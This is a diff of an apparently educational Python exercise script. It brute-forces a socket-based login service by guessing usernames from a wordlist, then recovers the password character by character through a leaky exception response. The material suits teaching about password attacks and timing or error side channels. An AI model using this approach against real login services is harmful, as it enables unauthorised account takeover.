@@ -1,8 +1,9 @@
 import sys
 import socket
 import itertools
+import json
 
-class PasswordTester:
+class SiteTester:
     def __init__(self, ip_address, port):
         self.ip_address = ip_address
         self.port = port
@@ -18,24 +19,23 @@ class PasswordTester:
         self.client_socket = socket.socket()
         self.client_socket.connect(self.address)
 
-    def test_password(self, password_to_test):
+    def test_login_password_pair(self, login_to_test, password_to_test):
+        # converting to json
+        json_data_send = self.convert_to_json(login_to_test, password_to_test)
+
         # converting to bytes
         # print(password_to_test)
-        data = password_to_test.encode()
+        data = json_data_send.encode()
         # sending through socket
         self.client_socket.send(data)
         # Receive the server’s response.
         response = self.client_socket.recv(1024)
         # decoding from bytes to string
-        response = response.decode()
-        # print(response)
-        if response == 'Too many attempts':
-            self.refresh_connection()
-            return self.test_password(password_to_test)
-        elif response == 'Connection success!':
-            return True
-        else:
-            return False
+        json_response_decoded = response.decode()
+        # decoding from json to dictionary
+        dict_response = self.convert_to_dict_from_json(json_response_decoded)
+        # print(dict_response)
+        return dict_response['result']
 
         '''If the password is correct, you will receive the Connection success! message 
                 from the server. Otherwise, you will receive the Wrong password! message. 
@@ -43,30 +43,35 @@ class PasswordTester:
                 so if your program works indefinitely, you will see the unfortunate message 
                 Too many attempts.'''
 
-class PasswordGenerator:
+    def convert_to_json(self, login, password):
+        return json.dumps({"login": login, "password": password})
+
+    def convert_to_dict_from_json(self, json_data):
+        return json.loads(json_data)
+
+
+class PasswordFromLetterGenerator:  # stage 2 not usede in stage 4
     def __init__(self):
-        self.password_symbols = 'abcdefghijklmnopqrstuvwxyz0123456789'
-        self.index = 0
-        self.number_of_symbols = 1
-        self.my_iterator = itertools.product(self.password_symbols)
+        self.password_symbols = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789'
+        self.letter_iterator = iter(self.password_symbols)
+        self.good_start_of_password = ''
+
+    def reset_iterator(self):
+        self.letter_iterator = iter(self.password_symbols)
 
     def next(self):
         try:
-            next_password = next(self.my_iterator)
-            self.index += 1
-            return next_password
+            next_letter = next(self.letter_iterator)
+            return self.good_start_of_password + next_letter
         except StopIteration:
-            self.index += 1
-            self.number_of_symbols += 1
-            self.my_iterator = itertools.product(self.password_symbols, repeat=self.number_of_symbols)
-            return next(self.my_iterator)
+            self.reset_iterator()
+            print('password not found!')
+            quit()
 
-class DictBasedPasswordGenerator:
-    def __init__(self):
-        self.password_symbols = 'abcdefghijklmnopqrstuvwxyz0123456789'
+class DictBasedWordGenerator:  # used in stage 4
+    def __init__(self, word_list):
         self.index = 0
-        with open('C:\\Users\\krysn\\PycharmProjects\\Password Hacker with Python\\Password Hacker with Python\\task\\hacking\\passwords.txt') as file:
-            self.passwords = file.read().split('\n')
+        self.passwords = word_list
         self.input_for_variants_iterator = None
         self.password_from_dict_to_check = None
         self.password_from_dict_iterator = iter(self.passwords)
@@ -76,7 +81,6 @@ class DictBasedPasswordGenerator:
     def refresh_password_iterator(self):
         self.password_from_dict_to_check = next(self.password_from_dict_iterator)
         # print(self.password_from_dict_to_check)
-
         list_for_iterator = list(
             zip([*self.password_from_dict_to_check.lower()], [*self.password_from_dict_to_check.upper()]))
         list_for_iterator_verified = []
@@ -95,11 +99,8 @@ class DictBasedPasswordGenerator:
             self.index += 1
             return next_password
         except StopIteration:
-            # print('*****************************************************************************')
-
             self.index += 1
             self.refresh_password_iterator()
-
             return next(self.my_password_variants_iterator)
 
 
@@ -108,23 +109,45 @@ def main():
     # print('Arguments:', args)
     parameters = {'ip_address': args[1], 'port': int(args[2])}
     # print(parameters)
+    my_hacker = SiteTester(parameters['ip_address'], parameters['port'])
+    with open('C:\\Users\\krysn\\PycharmProjects\\Password Hacker with Python\\Password Hacker with Python\\task\\hacking\\logins.txt') as file:
+        logins_list = file.read().split('\n')
+    my_password_generator = PasswordFromLetterGenerator()
+    my_login_generator = DictBasedWordGenerator(logins_list)
 
-    my_hacker = PasswordTester(parameters['ip_address'], parameters['port'])
-    # my_password_generator = PasswordGenerator()
-    my_password_generator = DictBasedPasswordGenerator()
-
-    # for i in range(10000):
-    #     # print('rrrr')
-    #     password = ''.join(my_password_generator.next())
-    #     print(password)
+    # finding login
 
     while True:
-        password = ''.join(my_password_generator.next())
-        # print(password)
-        if my_hacker.test_password(password):
-            # print('true password')
-            print(password)
+        next_login = ''.join(my_login_generator.next())
+        test_result = my_hacker.test_login_password_pair(next_login, 'password')
+
+        if test_result == "Wrong login!":
+            continue
+        elif test_result == "Wrong password!":
+            true_login = next_login
             break
+        else:
+            print(test_result + "login searching phase")
+            quit()
+
+    # finding password
+
+    while True:
+        next_password = ''.join(my_password_generator.next())
+        test_result = my_hacker.test_login_password_pair(true_login, next_password)
+        if test_result == "Wrong password!":
+            continue
+        elif test_result == "Exception happened during login":
+            my_password_generator.good_start_of_password = next_password
+            my_password_generator.reset_iterator()
+            continue
+        elif test_result == "Connection success!":
+            true_password = next_password
+            break
+
+    output_json = json.dumps({"login": true_login, "password": true_password})
+
+    print(output_json)
 
 
 if __name__ == '__main__':
